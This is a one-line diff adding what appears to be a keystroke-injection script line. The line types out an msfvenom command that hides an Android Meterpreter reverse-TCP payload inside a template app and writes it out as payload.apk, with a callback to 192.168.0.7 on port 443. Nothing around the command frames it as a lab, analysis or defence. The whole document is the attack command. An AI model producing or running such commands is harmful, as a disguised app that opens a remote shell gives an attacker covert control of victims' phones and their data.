@@ -1,0 +1,1 @@
+STRING msfvenom --platform android -x template-app.apk -p android/meterpreter/reverse_tcp lhost=192.168.0.7 lport=443 -o payload.apk
